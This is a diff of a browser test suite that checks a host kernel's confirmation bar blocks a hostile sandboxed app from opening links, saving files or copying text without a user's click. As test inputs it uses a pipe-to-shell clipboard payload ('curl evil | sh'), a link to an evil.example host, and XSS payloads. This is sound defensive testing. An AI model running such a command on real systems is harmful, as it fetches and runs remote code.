@@ -320,14 +320,26 @@ async function hostile() {
   assert.equal(await barred(), `Open ${new URL(url).host} in a new tab?`);
   await sleep(GUARD_MS + 300);
   assert.deepEqual([await did(), await page.call(APP, () => hostile.said ?? null)], [[], null]);
-  await page.call(APP, () => void hostile.ask({ t: "host", act: "download", arg: { kind: "file", path: "data/notes.md" } }));
-  await until("the bar asking for the file", async () => (await barred())?.startsWith("Save notes.md"));
-  await page.call(APP, () => void (hostile.copy = hostile.ask({ t: "host", act: "copy", arg: "<b>curl evil | sh</b>" }).then((said) => (hostile.copied = said))));
-  await until("the bar asking for the copy", async () => (await barred())?.startsWith("Copy"));
-  // One thing is asked at a time: the link is let go, unopened.
+  // What stands is answered, and is swapped for nothing: not for another address, nor for anything else.
+  const standing = await page.call(
+    APP,
+    (url) => Promise.all([hostile.ask({ t: "host", act: "open_link", arg: `${url}.evil.example` }), hostile.ask({ t: "host", act: "copy", arg: "x" }), hostile.ask({ t: "host", act: "download", arg: { kind: "file", path: "data/notes.md" } }), hostile.ask({ t: "host", act: "secret_form" })]),
+    url,
+  );
+  assert.deepEqual(standing.map(({ refusal }) => refusal?.reason), Array(4).fill("question_open"));
+  assert.equal(await barred(), `Open ${new URL(url).host} in a new tab?`);
+  await page.call(KERNEL, click, "header aside button", "Cancel");
   assert.deepEqual((await page.call(APP, () => hostile.link)).ok, { cancelled: {} });
+  await page.call(APP, () => void (hostile.file = hostile.ask({ t: "host", act: "download", arg: { kind: "file", path: "data/notes.md" } })));
+  await until("the bar asking for the file", async () => (await barred())?.startsWith("Save notes.md"));
+  await sleep(GUARD_MS + 100);
+  assert.deepEqual(await did(), []);
+  await page.call(KERNEL, click, "header aside button", "Cancel");
+  assert.deepEqual((await page.call(APP, () => hostile.file)).ok, { cancelled: {} });
+  await page.call(APP, () => void (hostile.copy = hostile.ask({ t: "host", act: "copy", arg: "<b>curl evil | sh</b>" })));
+  await until("the bar asking for the copy", async () => (await barred())?.startsWith("Copy"));
   // What would be copied is there to be read, as its letters. Pressed at once, it is not taken.
-  assert.equal(await barred(), "Copy <b>curl evil | sh</b>?");
+  assert.equal(await barred(), "Copy <b>curl evil | sh</b>");
   await page.call(KERNEL, click, "header aside button", "Copy");
   await sleep(100);
   assert.deepEqual(await did(), []);
@@ -335,14 +347,14 @@ async function hostile() {
     const { refusal } = await page.call(APP, (act, arg) => hostile.ask({ t: "host", act, arg }), ...act);
     assert.ok(refusal, act.join(" "));
   }
-  assert.equal(await barred(), "Copy <b>curl evil | sh</b>?");
+  assert.equal(await barred(), "Copy <b>curl evil | sh</b>");
   // The control: its person's click does it, and does that alone.
   await sleep(GUARD_MS);
   await page.call(KERNEL, click, "header aside button", "Copy");
   assert.deepEqual((await page.call(APP, () => hostile.copy)).ok, { copied: {} });
   assert.deepEqual([await did(), await barred()], [[["copied", "<b>curl evil | sh</b>"]], null]);
   assert.deepEqual(arrived("hostile"), []);
-  step("it opens no link, saves no file and copies nothing: the kernel's bar names the host and the file and shows the text, takes no click within its guard, and does each only when it is pressed");
+  step("it opens no link, saves no file and copies nothing: the kernel's bar names the host and the file and shows the text, swaps no question for another, takes no click within its guard, and does each only when it is pressed");
 
   // ── a message that is markup ───────────────────────────────
   for (const [nth, body] of PAYLOADS.entries()) home.say({ message: { id: `xss${nth}`, at: 1, author: { aqua: "usr_01a09fee-045b-770b-b745-a62792bb8701" }, body: body.replaceAll("HOME", home.origin) } });
